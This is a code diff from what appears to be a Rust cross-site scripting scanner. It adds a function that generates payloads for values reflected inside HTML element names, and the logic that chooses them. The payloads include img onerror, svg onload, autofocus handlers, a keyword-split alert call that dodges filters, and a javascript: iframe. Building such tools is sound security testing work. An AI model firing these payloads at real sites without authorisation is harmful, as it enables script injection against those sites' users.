@@ -52,6 +52,27 @@ fn statement_after_string(param: &Param, quote: char) -> String {
     format!("{};", closer.strip_prefix(quote).unwrap_or(closer))
 }
 
+/// An element and its attributes for a value that names one (`<{{tag}} class="…">`).
+/// Escaped markup needs no more than white space there, or a `/`. The last one is for
+/// a name that starts before the value.
+fn element_payloads(param: &Param) -> Vec<String> {
+    let call = match call(param) {
+        Some(call) if !param.case_folded => call,
+        _ => crate::payload::synthesis::REFERENCE_CALL,
+    };
+    [
+        format!("img src=x onerror={call} class={{CLASS}} x="),
+        format!("svg/onload={call}//"),
+        format!("svg onload={call} class={{CLASS}} x="),
+        format!("x onfocus={call} autofocus tabindex=0 class={{CLASS}} x="),
+        // Without the name of a dialog, and without a handler.
+        "img src=x onerror=self[`al`+`ert`](1) class={CLASS} x=".to_string(),
+        "iframe src=javascript:alert(1) class={CLASS} x=".to_string(),
+    ]
+    .map(|payload| markers::fill_markers(&payload))
+    .to_vec()
+}
+
 /// The payloads for `param`, whose active probe `page` answers. A page that
 /// refused the probe shows nothing of it.
 pub(super) fn payloads(param: &Param, page: &str) -> Vec<String> {
@@ -78,6 +99,9 @@ pub(super) fn payloads(param: &Param, page: &str) -> Vec<String> {
             }
             _ => Vec::new(),
         };
+    }
+    if copies::names_element(page) {
+        return element_payloads(param);
     }
     let (Some(quote), Some(call)) = (script_quote(param), call(param)) else {
         return Vec::new();
